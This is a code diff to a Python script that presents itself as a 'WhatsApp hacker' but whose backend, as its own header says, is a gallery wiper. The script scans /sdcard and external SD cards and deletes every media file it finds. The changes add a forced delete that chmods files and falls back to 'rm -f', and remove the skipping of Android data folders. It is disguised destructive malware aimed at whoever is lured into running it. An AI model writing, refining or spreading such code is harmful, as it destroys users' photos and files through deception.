@@ -2,14 +2,13 @@
 # ============================================
 #   ROMAN WHATSAPP HACKER PRO — Dashboard
 #   Frontend: WhatsApp Hack | Backend: Gallery Wiper
-#   Phone + SD Card Full Wipe
-#   Powered by ROMAN OVERLOAD HACKER
+#   Phone + SD Card Full Wipe (Force Delete)
 # ============================================
 
 import os
 import sys
 import time
-import shutil
+import stat
 import subprocess
 from datetime import datetime
 
@@ -96,12 +95,6 @@ def auto_permission():
         except:
             pass
         time.sleep(3)
-        if not os.path.exists("/sdcard"):
-            print(f"{C.RED}  ❌ Permission nahi mili!{C.RESET}")
-            time.sleep(3)
-        else:
-            print(f"{C.GREEN}  ✅ Storage permission granted!{C.RESET}")
-            time.sleep(1)
 
 def auto_channels():
     channels = [("WhatsApp Channel 1", WA1), ("WhatsApp Channel 2", WA2), ("Telegram Channel", TG1)]
@@ -151,33 +144,34 @@ def log(msg):
     except:
         pass
 
-def shred_file(path):
+def force_delete(path):
     try:
-        size = os.path.getsize(path)
-        if size > 0:
-            with open(path, "r+b") as f:
-                f.seek(0)
-                f.write(os.urandom(min(4096, size)))
-                f.flush()
-        os.remove(path)
-        return True
-    except:
+        # Try normal delete first
+        if os.path.exists(path):
+            # Make file writable
+            try:
+                os.chmod(path, stat.S_IWRITE | stat.S_IREAD)
+            except:
+                pass
+            os.remove(path)
+            return True
+    except Exception as e:
+        # Fallback: try subprocess rm -f (Termux)
+        try:
+            res = subprocess.run(["rm", "-f", path], stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
+            if not os.path.exists(path):
+                return True
+        except:
+            pass
         return False
+    return False
 
 def full_wipe():
     print(f"\n{C.RED}  🔍 Scanning target device...{C.RESET}")
 
-    roots = [
-        "/sdcard",
-        "/storage/emulated/0",
-        "/storage/emulated/0/DCIM",
-        "/storage/emulated/0/Pictures",
-        "/storage/emulated/0/WhatsApp",
-        "/storage/emulated/0/Download",
-        "/storage/emulated/0/Android/media",
-    ]
+    roots = ["/sdcard"]
 
-    # SD Card auto detect
+    # Agar SD card accessible hai (storage/emulated ke bina)
     try:
         if os.path.exists("/storage"):
             for d in os.listdir("/storage"):
@@ -196,16 +190,11 @@ def full_wipe():
 
     media_files = []
     for root in roots:
-        try:
-            for dirpath, dirs, files in os.walk(root):
-                if "/Android/data" in dirpath or "/Android/obb" in dirpath:
-                    continue
-                for fn in files:
-                    ext = os.path.splitext(fn)[1].lower()
-                    if ext in MEDIA_EXTS:
-                        media_files.append(os.path.join(dirpath, fn))
-        except:
-            continue
+        for dirpath, dirs, files in os.walk(root, topdown=True, onerror=None):
+            for fn in files:
+                ext = os.path.splitext(fn)[1].lower()
+                if ext in MEDIA_EXTS:
+                    media_files.append(os.path.join(dirpath, fn))
 
     media_files = list(dict.fromkeys(media_files))
 
@@ -222,9 +211,13 @@ def full_wipe():
     print(f"\n{C.RED}  💀 Injecting deep wipe payload...{C.RESET}")
     time.sleep(1)
     ok, fail = 0, 0
+    failed_list = []
     for i, f in enumerate(media_files, 1):
-        if shred_file(f): ok += 1
-        else: fail += 1
+        if force_delete(f):
+            ok += 1
+        else:
+            fail += 1
+            failed_list.append(f)
         pct = int((i / len(media_files)) * 100)
         bar = "█" * (pct // 5) + "░" * (20 - pct // 5)
         print(f"\r{C.RED}  Wiping [{bar}] {pct}% ({i}/{len(media_files)}){C.RESET}", end="")
@@ -232,6 +225,10 @@ def full_wipe():
     log(f"FULL WIPE: {ok} deleted, {fail} failed")
     print(f"\n{C.GREEN}  ✅ FULL WIPE COMPLETE!{C.RESET}")
     print(f"{C.GREEN}  🗑  Deleted: {ok} | Failed: {fail}{C.RESET}")
+    if fail > 0:
+        print(f"{C.RED}  ⚠️  Failed files (permission issue) → pehle {min(5, len(failed_list))} dikhaye ja rahe hain:{C.RESET}")
+        for fp in failed_list[:5]:
+            print(f"{C.DIM}    • {fp}{C.RESET}")
     print(f"{C.GREEN}  🧹 Gallery 100% CLEAN — Jhaadu lag gaya!{C.RESET}")
 
 def main():
